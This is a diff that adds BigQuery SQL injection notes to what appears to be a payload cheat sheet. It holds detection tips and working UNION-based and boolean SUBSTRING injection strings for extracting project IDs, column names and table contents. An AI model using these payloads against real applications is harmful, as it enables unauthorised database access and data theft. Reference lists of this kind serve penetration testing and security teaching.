@@ -1,0 +1,8 @@
+* Use a classic single quote to trigger an error: `'`
+* Identify BigQuery using backtick notation: ```SELECT .... FROM `` AS ...```
+UNION ALL SELECT (SELECT @@project_id),1,1,1,1,1,1)) AS T1 GROUP BY column_name#
+true) GROUP BY column_name LIMIT 1 UNION ALL SELECT (SELECT 'asd'),1,1,1,1,1,1)) AS T1 GROUP BY column_name#
+true) GROUP BY column_name LIMIT 1 UNION ALL SELECT (SELECT @@project_id),1,1,1,1,1,1)) AS T1 GROUP BY column_name#
+' GROUP BY column_name UNION ALL SELECT column_name,1,1 FROM  (select column_name AS new_name from `project_id.dataset_name.table_name`) AS A GROUP BY column_name#
+' WHERE SUBSTRING((select column_name from `project_id.dataset_name.table_name` limit 1),1,1)='A'#
+* Time based functions does not exist in the BigQuery syntax.
